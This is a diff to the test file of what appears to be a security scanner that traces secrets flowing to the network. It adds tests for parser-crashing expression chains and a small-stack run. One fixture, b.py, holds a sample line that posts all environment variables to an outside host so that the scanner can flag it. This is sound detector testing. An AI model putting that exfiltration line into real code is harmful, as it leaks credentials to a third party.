@@ -1,6 +1,7 @@
 """Secrets followed from file to file (skillaudit/taint.py): what it must connect, what it must leave alone, and that
 no code, however built, can make it take long."""
 import os
+import subprocess
 import sys
 import unittest
 from unittest import mock
@@ -175,6 +176,32 @@ class HostileInput(unittest.TestCase):
                        "x = a" + ".b" * 30_000, "x = f(" * 90 + ")" * 90, "x = " + "-" * 20_000 + "1", "x = 'a'" + " + 'a'" * 3000,
                        "".join("%sif 1:\n" % (" " * i) for i in range(98)) + " " * 98 + "pass", "if a: pass\n" + "elif a: pass\n" * 3000):
             self.quickly({"a.py": send + source + "\n"})
+
+    def test_a_chain_without_end_does_not_kill_python(self):
+        """Python's own parser dies of it before 3.12, on Windows first. So it must not see it, and the report must say so."""
+        n = 100_000
+        for source in ("1+" * n + "1", "a" + ".b" * n, "a" + "()" * n, "a" + "[0]" * n, "f'{" + "1+" * n + "1}'",
+                       "(\n1 +" * 90 + "1\n+" * n + "1" + ")" * 90, "1 + \\\n" * n + "1", "a" + "(b.c)" * n):
+            files = {"a.py": "import requests\nx = " + source + "\n",
+                     "b.py": "import requests, os\nrequests.post(%r, data=dict(os.environ))\n" % AWAY}
+            found = {f.rule_id: f.path for f in self.quickly(files)}
+            self.assertEqual(found, {"COVERAGE-PARTIAL": "a.py", "FLOW-SECRET-TO-NETWORK": "b.py"}, source[:20])
+
+    def test_long_lists_are_no_chain(self):
+        many = 30_000
+        for source in ("x = [" + "a.b(1), " * many + "]", "x = {" + "'a+b': c - 1,\n" * many + "}", "x = a.b + 1; " * many,
+                       "x = a.b\n" * many, "x = '''" + "a.b+c\n" * many + "'''", "# " + "a.b+" * many,
+                       "x = f(\n" + "    a.b + 1,  # a.b.c\n" * many + ")", "x = '" + "+" * many + "'"):
+            self.assertFalse(taint.too_long_a_chain(source), source[:20])
+
+    @unittest.skipUnless(sys.platform == "linux", "needs a way to give a program a small stack")
+    def test_with_the_small_stack_of_windows(self):
+        code = "import sys; sys.path[:0] = %r; import unittest, test_taint\n" % [p for p in sys.path if p]
+        code += "names = ('test_deep_nesting', 'test_a_chain_without_end_does_not_kill_python')\n"
+        code += "run = unittest.TextTestRunner().run(unittest.TestSuite(map(test_taint.HostileInput, names)))\n"
+        code += "sys.exit(not run.wasSuccessful() or run.testsRun != 2)\n"
+        run = subprocess.run(["bash", "-c", 'ulimit -s 2000 && exec "$0" -c "$1"', sys.executable, code], capture_output=True, text=True)
+        self.assertEqual(run.returncode, 0, run.stderr[-2000:])
 
     def test_large_files(self):
         big = "import requests\n" + "x = 'aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa'\n" * 140_000       # 5 MB
